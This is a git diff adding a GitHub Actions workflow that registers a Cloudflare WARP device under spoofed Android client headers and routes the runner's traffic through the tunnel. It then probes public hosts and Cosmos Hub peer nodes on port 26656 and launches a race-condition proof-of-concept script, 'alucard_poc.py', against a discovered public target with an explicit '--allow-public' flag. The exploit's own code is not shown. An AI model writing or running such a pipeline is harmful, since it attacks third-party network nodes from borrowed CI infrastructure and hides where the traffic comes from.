@@ -1,0 +1,63 @@
+name: warp2
+on:
+  push:
+    paths:
+      - '.github/workflows/warp2.yml'
+  workflow_dispatch:
+
+jobs:
+  warp2:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 17
+    steps:
+      - uses: actions/checkout@v4
+      - name: install
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq wireguard-tools curl jq
+      - name: warp-up
+        run: |
+          set -e
+          wg genkey > /tmp/wpriv; wg pubkey < /tmp/wpriv > /tmp/wpub
+          TOS=$(date -u +%Y-%m-%dT%H:%M:%S.000Z)
+          jq -n --arg k "$(cat /tmp/wpub)" --arg t "$TOS" '{fcm_token:"",install_id:"",key:$k,locale:"en_US",model:"PC",tos:$t,serial_number:"",os_version:"16.0.0",key_type:"curve25519",tunnel_type:"wireguard"}' > /tmp/body.json
+          curl -s -m 30 -X POST "https://api.cloudflareclient.com/v0a5641/reg" -H "Content-Type: application/json" -H "User-Agent: 1.1.1.1/6.38.9-5641 (Android 16.0.0)" -H "CF-Client-Version: a-6.38.9-5641" --data @/tmp/body.json -o /tmp/resp.json
+          echo "REG id=$(jq -r .id /tmp/resp.json) type=$(jq -r .account.account_type /tmp/resp.json) usage=$(jq -r .account.usage /tmp/resp.json) err=$(jq -r .errors /tmp/resp.json 2>/dev/null)"
+          PEER=$(jq -r '.config.peers[0].public_key' /tmp/resp.json)
+          ADDR=$(jq -r '.config.interface.addresses.v4' /tmp/resp.json)
+          ENDPOINT=$(jq -r '.config.peers[0].endpoint.v4' /tmp/resp.json | sed 's/:0$/:2408/')
+          echo "ADDR=$ADDR PEER=$PEER ENDPOINT=$ENDPOINT"
+          printf '[Interface]\nPrivateKey = %s\n[Peer]\nPublicKey = %s\nAllowedIPs = 0.0.0.0/0\nEndpoint = %s\n' "$(cat /tmp/wpriv)" "$PEER" "$ENDPOINT" > /tmp/warp0.conf
+          sudo ip link add warp0 type wireguard
+          sudo wg setconf warp0 /tmp/warp0.conf
+          sudo ip addr add "$ADDR/32" dev warp0
+          sudo ip link set up dev warp0
+          sudo ip route replace default dev warp0
+          sleep 3
+          sudo wg show warp0 | head -12
+          echo "egress_after_warp=$(curl -4 -s -m 15 https://ifconfig.me || true)"
+          curl -4 -s -m 15 https://www.cloudflare.com/cdn-cgi/trace | head -8 || true
+      - name: probe
+        run: |
+          sudo python3 scripts/probe_matrix.py 1.1.1.1:443 8.8.8.8:53 9.9.9.9:53 140.82.121.3:22 140.82.112.3:22 93.184.216.34:80 78.46.79.242:26656 64.23.136.132:26656 | tee matrix.log
+          if grep -q "MATRIX-ECHO-ANY=1" matrix.log; then
+            HIT=$(grep "echo=YES" matrix.log | head -1 | awk '{print $2}')
+            if ! echo "$HIT" | grep -q ":26656$"; then
+              TR=$(cat scripts/targets_cosmoshub.txt | paste -sd' ')
+              sudo python3 scripts/probe_matrix.py $TR | tee sweep.log || true
+              HIT=$(grep "echo=YES" sweep.log | head -1 | awk '{print $2}')
+            fi
+            echo "$HIT" > /tmp/race_target
+          fi
+          echo "RACE_TARGET=$(cat /tmp/race_target 2>/dev/null || true)"
+      - name: race
+        run: |
+          if [ -s /tmp/race_target ]; then
+            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py $(cat /tmp/race_target) --allow-public --duration 180 --workers 4 --spray 1 --spray-rate 1 2>&1 | tee race.log
+          else
+            echo "no echo target; skip race" | tee race.log
+          fi
+      - name: summary
+        if: always()
+        run: |
+          tail -20 matrix.log 2>/dev/null || true
+          tail -20 sweep.log 2>/dev/null || true
+          tail -30 race.log 2>/dev/null || true
